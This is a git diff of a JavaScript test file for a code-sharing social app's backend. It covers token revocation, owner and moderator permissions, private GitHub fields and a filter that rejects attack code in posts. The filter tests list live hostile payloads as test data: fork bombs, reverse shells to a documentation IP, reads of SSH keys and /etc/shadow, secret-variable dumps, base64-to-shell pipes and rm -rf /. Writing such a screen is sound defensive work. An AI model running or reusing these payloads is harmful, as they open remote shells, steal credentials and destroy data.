@@ -1,11 +1,12 @@
 import test, { beforeEach } from "node:test";
 import assert from "node:assert/strict";
-import { createHmac } from "node:crypto";
+import { createHash, createHmac } from "node:crypto";
 
 import worker, {
   BADGE_ORDER,
   BADGE_PRIORITY,
   banUser,
+  bootstrapOwner,
   clearWordListCache,
   computeBadges,
   createPost,
@@ -20,6 +21,7 @@ import worker, {
   hashPasscode,
   linkGithub,
   loginOrRegister,
+  logout,
   markDmsRead,
   normalizeForFilter,
   parseExtraBadges,
@@ -30,6 +32,7 @@ import worker, {
   setMod,
   toggleFriend,
   unbanUsername,
+  unsafeProgramCode,
   updateProfile,
   verifyPasscode,
   yankPost,
@@ -209,9 +212,9 @@ const LINK_ENV = {
 };
 
 /** A valid 7-day relay session token for one user id. */
-function sessionToken(userId, secret = LINK_ENV.ENAID_SESSION_SECRET) {
+function sessionToken(userId, secret = LINK_ENV.ENAID_SESSION_SECRET, tv = 0) {
   const expires = Math.floor(Date.now() / 1000) + 3600;
-  const payload = `${userId}.${expires}`;
+  const payload = `${userId}.${tv}.${expires}`;
   const signature = createHmac("sha256", secret).update(payload).digest("hex");
   return `${payload}.${signature}`;
 }
@@ -367,6 +370,8 @@ const USER_COLUMNS = [
   "github_login",
   "github_only",
   "extra_badges",
+  "is_mod",
+  "token_version",
 ];
 
 function userRowCells({
@@ -378,6 +383,8 @@ function userRowCells({
   github_login = "",
   github_only = 0,
   extra_badges = "",
+  is_mod = 0,
+  token_version = 0,
 } = {}) {
   return [
     intCell(id),
@@ -388,6 +395,8 @@ function userRowCells({
     textCell(github_login),
     intCell(github_only),
     textCell(extra_badges),
+    intCell(is_mod),
+    intCell(token_version),
   ];
 }
 
@@ -418,7 +427,8 @@ function tursoStub(handle) {
       if (!result) return okResult();
       if (result.write) {
         writes.push({ sql, args });
-        return okResult([], [], result.affected || 0);
+        // a stub write means one row changed unless it says otherwise
+        return okResult([], [], result.affected ?? 1);
       }
       reads.push({ sql, args });
       return okResult(result.cols || [], result.rows || []);
@@ -771,8 +781,26 @@ test("get_state enriches every user with lowercase badges", async () => {
         const sql = stmt.sql;
         if (sql.includes("FROM users ORDER BY")) {
           return ok(
-            ["id", "username", "is_owner", "github_id", "extra_badges"],
-            [[int(3), text("hexwitch"), int(0), nul(), text("VIP, bug-hunter")]],
+            [
+              "id",
+              "username",
+              "is_owner",
+              "github_id",
+              "github_login",
+              "github_only",
+              "extra_badges",
+            ],
+            [
+              [
+                int(3),
+                text("hexwitch"),
+                int(0),
+                int(99),
+                text("hexwitch-gh"),
+                int(1),
+                text("VIP, bug-hunter"),
+              ],
+            ],
           );
         }
         if (sql.includes("FROM users WHERE is_owner = 0 ORDER BY id")) {
@@ -810,10 +838,16 @@ test("get_state enriches every user with lowercase badges", async () => {
     });
     const data = await response.json();
     const user = data.users[0];
+    // github identity stays private: only the badge boolean is public
+    assert.equal(user.has_github, true);
+    assert.equal(user.github_id, undefined);
+    assert.equal(user.github_login, undefined);
+    assert.equal(user.github_only, undefined);
     assert.equal(user.badge_stats.yanks_received, 1000);
     assert.equal(user.badge_stats.yanks_given, 10);
     assert.equal(user.badge_stats.friends, 3);
     assert.deepEqual(user.badges, [
+      "gh",
       "early",
       "coder",
       "yanker",
@@ -1045,6 +1079,9 @@ test("unban_username lifts the ban", async () => {
         rows: [userRowCells({ id: 1, username: "orparton", is_owner: 1 })],
       };
     }
+    if (sql.startsWith("SELECT banned_by FROM banned_usernames")) {
+      return { cols: ["banned_by"], rows: [[textCell("mod")]] };
+    }
     if (sql.startsWith("DELETE FROM banned_usernames")) {
       return { write: true, affected: 1 };
     }
@@ -1188,6 +1225,91 @@ test("an unreachable list source fails open", async () => {
     assert.ok(!(await hasBlockedContent({}, "b4dw0rd")));
     // the operator's own terms keep applying
     assert.ok(await hasBlockedContent({ ENAID_BLOCKED_TERMS: "badword" }, "b4dw0rd"));
+  } finally {
+    stub.restore();
+  }
+});
+
+test("the code safety screen names every attack family", () => {
+  const payloads = [
+    ":(){ :|:& };:",
+    "bomb(){ bomb|bomb& };bomb",
+    "while True:\n    os.fork()",
+    "for (;;) { fork(); }",
+    "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1",
+    "nc -e /bin/sh 203.0.113.9 4444",
+    "socat TCP:203.0.113.9:4444 EXEC:/bin/sh",
+    "import socket\ns=socket.socket()\ns.connect((h,p))\nos.dup2(s.fileno(),0)",
+    "cat ~/.ssh/id_rsa",
+    "cat /etc/shadow",
+    "cat .wrangler/config/default.toml",
+    "echo $TURSO_AUTH_TOKEN",
+    "echo $ENAID_SESSION_SECRET",
+    "echo aGk= | base64 -d | sh",
+    "exec(base64.b64decode(payload))",
+    "eval(atob(payload))",
+    "rm -rf / --no-preserve-root",
+  ];
+  for (const payload of payloads) {
+    assert.equal(unsafeProgramCode(payload), true, `not screened: ${payload}`);
+  }
+});
+
+test("ordinary programs pass the code safety screen", () => {
+  const safe = [
+    "print('hello world')",
+    "const xs = [1,2,3].map((n) => n * 2);",
+    "fn main() { println!(\"hi\"); }",
+    "import socket\ns = socket.socket()\ns.bind((\"localhost\", 0))",
+    "rm -rf ./build && cargo build",
+    "const encoded = Buffer.from('hi').toString('base64')",
+  ];
+  for (const payload of safe) {
+    assert.equal(unsafeProgramCode(payload), false, `false positive: ${payload}`);
+  }
+});
+
+test("create_post refuses attack code without writing a post", async () => {
+  const stub = sharedStateStub();
+  try {
+    for (const payload of [
+      ":(){ :|:& };:",
+      "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1",
+      "cat ~/.ssh/id_rsa",
+      "echo aGk= | base64 -d | sh",
+    ]) {
+      const response = await createPost(LINK_ENV, {
+        token: sessionToken(2),
+        caption: "snippet",
+        code_snippet: payload,
+        language: "python",
+      });
+      const data = await response.json();
+      assert.equal(response.status, 400);
+      assert.equal(data.error, "Post rejected by code safety filter.");
+      assert.equal(data.code, "unsafe_code");
+    }
+    assert.equal(
+      stub.writes.filter((entry) => entry.sql.includes("INSERT INTO posts"))
+        .length,
+      0,
+      "a rejected post is never written",
+    );
+  } finally {
+    stub.restore();
+  }
+});
+
+test("ascii and random posts are not screened as programs", async () => {
+  const stub = sharedStateStub();
+  try {
+    const response = await createPost(LINK_ENV, {
+      token: sessionToken(2),
+      caption: "art about shells",
+      code_snippet: ":(){ :|:& };:  // just text art",
+      language: "ascii",
+    });
+    assert.equal(response.status, 200);
   } finally {
     stub.restore();
   }
@@ -2453,6 +2575,11 @@ function sharedStateStub({ unread = 0, version = 1 } = {}) {
       meta.version += 1;
       return { write: true };
     }
+    if (sql.startsWith("UPDATE state_meta")) {
+      // the flush only matters when a bump is pending; these cases never
+      // coalesce, so it changes nothing
+      return { write: true, affected: 0 };
+    }
     if (sql === "SELECT * FROM users WHERE id = ?") {
       return meRow({ id: 2, username: "alice" });
     }
@@ -2564,6 +2691,188 @@ test("an If-None-Match ETag short-circuits an anonymous poll", async () => {
     assert.equal(data.unchanged, true);
     assert.equal(data.posts, undefined);
     assert.equal(postsReads(stub), 1, "the cached feed answered without Turso");
+  } finally {
+    stub.restore();
+  }
+});
+
+// ------------------------------------------------------ security hardening
+
+test("passcode registration cannot claim the reserved official handle", async () => {
+  const stub = tursoStub((sql) => {
+    if (sql.includes("FROM banned_usernames")) return { cols: ["username"], rows: [] };
+    if (sql.includes("WHERE username = ?")) return { cols: USER_COLUMNS, rows: [] };
+    return null;
+  });
+  try {
+    const response = await loginOrRegister(LINK_ENV, {
+      username: "orparton",
+      passcode: "secret1",
+    });
+    const data = await response.json();
+    assert.equal(response.status, 403);
+    assert.equal(data.code, "reserved");
+    assert.equal(data.error, "that handle is reserved for the official account");
+    assert.equal(stub.writes.length, 0);
+  } finally {
+    stub.restore();
+  }
+});
+
+test("matching the official handle does not promote an existing row", async () => {
+  const salt = "00112233445566778899aabbccddeeff";
+  const legacy = `sha256$${salt}$${createHash("sha256")
+    .update(salt + "secret1")
+    .digest("hex")}`;
+  const stub = tursoStub((sql) => {
+    if (sql.includes("FROM banned_usernames")) return { cols: ["username"], rows: [] };
+    if (sql.includes("WHERE username = ?")) {
+      return {
+        cols: USER_COLUMNS,
+        rows: [userRowCells({ id: 1, username: "orparton", passcode_hash: legacy })],
+      };
+    }
+    if (sql.includes("FROM users WHERE id = ?")) {
+      return {
+        cols: USER_COLUMNS,
+        rows: [userRowCells({ id: 1, username: "orparton", passcode_hash: legacy })],
+      };
+    }
+    return null;
+  });
+  try {
+    const response = await loginOrRegister(LINK_ENV, {
+      username: "orparton",
+      passcode: "secret1",
+    });
+    const data = await response.json();
+    assert.equal(response.status, 200);
+    assert.equal(data.user.is_owner, 0);
+    assert.ok(
+      !stub.writes.some((write) => write.sql.includes("SET is_owner")),
+      "a handle match never grants [owner]",
+    );
+  } finally {
+    stub.restore();
+  }
+});
+
+test("logout bumps token_version so every live token dies", async () => {
+  const stub = tursoStub((sql) => {
+    if (sql.includes("FROM users WHERE id = ?")) {
+      return { cols: USER_COLUMNS, rows: [userRowCells({ id: 7, token_version: 1 })] };
+    }
+    if (sql.startsWith("UPDATE users SET token_version")) return { write: true };
+    return null;
+  });
+  try {
+    const response = await logout(LINK_ENV, { token: sessionToken(7, undefined, 1) });
+    assert.equal(response.status, 200);
+    assert.ok(
+      stub.writes.some((write) => write.sql.includes("token_version = token_version + 1")),
+      "logout revokes the session generation",
+    );
+  } finally {
+    stub.restore();
+  }
+});
+
+test("a token minted before a revocation is rejected", async () => {
+  const stub = tursoStub((sql) => {
+    if (sql.includes("FROM users WHERE id = ?")) {
+      return { cols: USER_COLUMNS, rows: [userRowCells({ id: 7, token_version: 2 })] };
+    }
+    return null;
+  });
+  try {
+    const response = await pinPost(LINK_ENV, {
+      token: sessionToken(7, undefined, 1),
+      post_id: 3,
+    });
+    assert.equal(response.status, 401);
+    assert.equal(stub.writes.length, 0);
+  } finally {
+    stub.restore();
+  }
+});
+
+test("bootstrap_owner grants [owner] only with the configured secret", async () => {
+  let isOwner = 0;
+  const stub = tursoStub((sql) => {
+    if (sql.includes("FROM users WHERE id = ?")) {
+      return { cols: USER_COLUMNS, rows: [userRowCells({ id: 7, is_owner: isOwner })] };
+    }
+    if (sql.startsWith("UPDATE users SET is_owner")) {
+      isOwner = 1;
+      return { write: true };
+    }
+    return null;
+  });
+  const env = { ...LINK_ENV, ENAID_OWNER_BOOTSTRAP: "sesame" };
+  try {
+    const denied = await bootstrapOwner(env, {
+      token: sessionToken(7),
+      bootstrap: "wrong",
+    });
+    assert.equal(denied.status, 403);
+    assert.equal(isOwner, 0);
+
+    const response = await bootstrapOwner(env, {
+      token: sessionToken(7),
+      bootstrap: "sesame",
+    });
+    const data = await response.json();
+    assert.equal(response.status, 200);
+    assert.equal(data.user.is_owner, 1);
+  } finally {
+    stub.restore();
+  }
+});
+
+test("a [mod] cannot lift a ban the [owner] issued", async () => {
+  const stub = tursoStub((sql) => {
+    if (sql.includes("FROM users WHERE id = ?")) {
+      return {
+        cols: USER_COLUMNS,
+        rows: [userRowCells({ id: 7, is_mod: 1, is_owner: 0 })],
+      };
+    }
+    if (sql.startsWith("SELECT banned_by FROM banned_usernames")) {
+      return { cols: ["banned_by"], rows: [[textCell("owner")]] };
+    }
+    return null;
+  });
+  try {
+    const response = await unbanUsername(LINK_ENV, {
+      token: sessionToken(7),
+      username: "hexwitch",
+    });
+    const data = await response.json();
+    assert.equal(response.status, 403);
+    assert.equal(data.error, "only an [owner] can lift an owner ban");
+    assert.ok(!stub.writes.some((write) => write.sql.startsWith("DELETE")));
+  } finally {
+    stub.restore();
+  }
+});
+
+test("a no-op write does not bump the shared version", async () => {
+  const stub = tursoStub((sql) => {
+    if (sql.includes("FROM users WHERE id = ?")) {
+      return { cols: USER_COLUMNS, rows: [userRowCells({ id: 7 })] };
+    }
+    return null; // the UPDATE matches nothing: nothing was marked read
+  });
+  try {
+    const response = await markDmsRead(LINK_ENV, { token: sessionToken(7) });
+    const data = await response.json();
+    assert.equal(response.status, 200);
+    assert.equal(data.marked, 0);
+    assert.equal(stub.writes.length, 0);
+    assert.ok(
+      !stub.writes.some((write) => write.sql.includes("INSERT INTO state_meta")),
+      "a no-op write leaves the cache generation alone",
+    );
   } finally {
     stub.restore();
   }
